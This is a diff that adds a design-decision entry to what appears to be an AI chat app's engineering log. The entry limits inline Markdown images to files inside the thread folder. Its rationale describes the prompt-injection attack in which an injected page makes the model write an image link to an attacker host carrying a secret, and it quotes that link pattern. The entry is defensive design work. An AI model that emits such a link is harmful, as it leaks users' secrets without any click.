@@ -3220,3 +3220,23 @@ output tokens, 64,000 for Haiku 4.5. Codex's catalog has no output limit field.
 Outcome: 0.9.1 on the A059, Claude Sonnet 5.5, same request: the run wrote
 artifacts/dust-riders.html after about 6 minutes and answered; the game opens
 in the viewer.
+
+## D-204 · 2026-12-20 · Pictures in answers, from the thread folder only — proposed
+The user wanted lessons with diagrams in the chat, as the ChatGPT app shows
+them. A line that holds only `![caption](path)` is now an image block
+(MarkdownParser): an .svg file is drawn by the existing locked-down SvgView
+(an `<img>` with a data address, no script, no network), any other file is
+decoded at the chat's width through ThreadChatImages.full, and the caption
+shows under it; a tap opens it full size. Only a relative path inside the
+thread folder counts: a web address, an absolute path, a scheme
+(data:, content:) or ".." stays text, as before.
+Why: a picture loaded from a web address leaks data with no click (the
+published Markdown-image attack: an injected page makes the model write
+`![](https://attacker/?d=<secret>)`), and it would bypass D-143, because the
+request happens when the answer is drawn, not in a tool call. The Jev guard
+(D-144) is no wall here: it is off by default, cannot deny, and never sees a
+drawn image. Pictures from the web would come later through a tool that saves
+them into the thread, which D-143 already covers.
+Outcome: 0.9.1 on the A059, GPT-6 Luna with the teach skill, "Teach me what
+a load balancer is": the model wrote artifacts/lesson-1-*.svg and the lesson
+showed it inline with its caption, between the steps and the next section.
